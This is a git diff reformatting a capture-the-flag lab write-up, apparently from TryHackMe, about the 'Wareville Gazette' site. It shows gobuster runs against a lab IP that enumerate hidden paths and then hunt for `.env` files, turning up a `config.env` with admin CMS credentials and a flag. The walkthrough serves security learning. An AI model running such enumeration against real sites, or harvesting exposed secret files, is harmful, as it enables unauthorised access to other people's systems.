@@ -38,14 +38,23 @@ Opened up The Wareville Gazette site.
 
 Gobuster requires a target site and a wordlist. A wordlist is a text file with one folder or file name guess per line, like admin, login, backup, config
 
-Opened terminal, pasted `gobuster dir -u http://10.114.173.66 -w /usr/share/wordlists/dirb/common.txt`
+Opened terminal, pasted:
 
+```sh
+gobuster dir -u http://10.114.173.66 -w /usr/share/wordlists/dirb/common.txt
+```
 
-`gobuster dir - search for hidden folders and files
--u http://10.114.173.66 - here's the website to check
+The command options mean:
+
+```text
+gobuster dir - search for hidden folders and files
+-u http://10.114.173.66 - here's the website to check
 -w /usr/share/wordlists/dirb/common.txt - here's the list of names to try
+```
 
-Results::
+Results:
+
+```text
 root@ip-10-114-187-7:~# gobuster dir -u http://10.114.173.66 -w /usr/share/wordlists/dirb/common.txt
 ===============================================================
 Gobuster v3.6
@@ -71,22 +80,25 @@ Progress: 4614 / 4615 (99.98%)
 ===============================================================
 Finished
 ===============================================================
-root@ip-10-114-187-7:~# `
+root@ip-10-114-187-7:~#
+```
 
+Status code:
 
-Status code	
-200	Found it, and it's open; this is a real page you can visit
-301	Found it, but it redirects somewhere else; still worth a look
-403	Found it, but it's locked. Interesting, but not somewhere we can get into today
-
+- `200` Found it, and it's open; this is a real page you can visit
+- `301` Found it, but it redirects somewhere else; still worth a look
+- `403` Found it, but it's locked. Interesting, but not somewhere we can get into today
 
 `http://10.114.173.66/admin/` - staff login page
 
+Running the same command instead, this time adding `-x env` at the end. This should search the same list but append `.env` to each name. These small settings files could store database logins or admin passwords.
 
-Running same command instead, this time running `-x .env` at the end. This should search the same list but `.env` at the end, small settings files. Could store database logins or admin passwords.
+```sh
+gobuster dir -u http://10.114.173.66 -w /usr/share/wordlists/dirb/common.txt -x env
+```
 
-
-`root@ip-10-114-187-7:~# gobuster dir -u http://10.114.173.66 -w /usr/share/wordlists/dirb/common.txt -x env
+```text
+root@ip-10-114-187-7:~# gobuster dir -u http://10.114.173.66 -w /usr/share/wordlists/dirb/common.txt -x env
 ===============================================================
 Gobuster v3.6
 by OJ Reeves (@TheColonial) & Christian Mehlmauer (@firefart)
@@ -115,18 +127,21 @@ Starting gobuster in directory enumeration mode
 Progress: 9228 / 9230 (99.98%)
 ===============================================================
 Finished
-===============================================================`
+===============================================================
+root@ip-10-114-187-7:~#
+```
 
+A new file turns up: `/config.env`, reachable with status 200.
 
-New file turns up, `/config.env`, reachable with status 200
+It contains:
 
-Contains:
-`APP_NAME=Wareville Gazette CMS
+```env
+APP_NAME=Wareville Gazette CMS
 CMS_USERNAME=admin
-CMS_PASSWORD=Gazette2026!`
+CMS_PASSWORD=Gazette2026!
+```
 
-
-Flag captured - `THM{WEBSITE_HACKED001}`
+Flag captured: `THM{WEBSITE_HACKED001}`
 
 Draft - Two strangers spotted casing downtown storefronts, could be the culprits! draft not openable.
 
@@ -163,4 +178,4 @@ Flow:
 
 ## Lessons Learned
 Gobuster is a tool for directory brute-forcing - Requires a wordlist and a target site
-`-x + " " + . + "filetype"` - searches the same word list, but specific file types. `'-x .env'` at the end of command will run same wordlist, but look for .env at the end.
+`-x + " " + . + "filetype"` - searches the same word list, but specific file types. `-x .env` at the end of command will run same wordlist, but look for .env at the end.
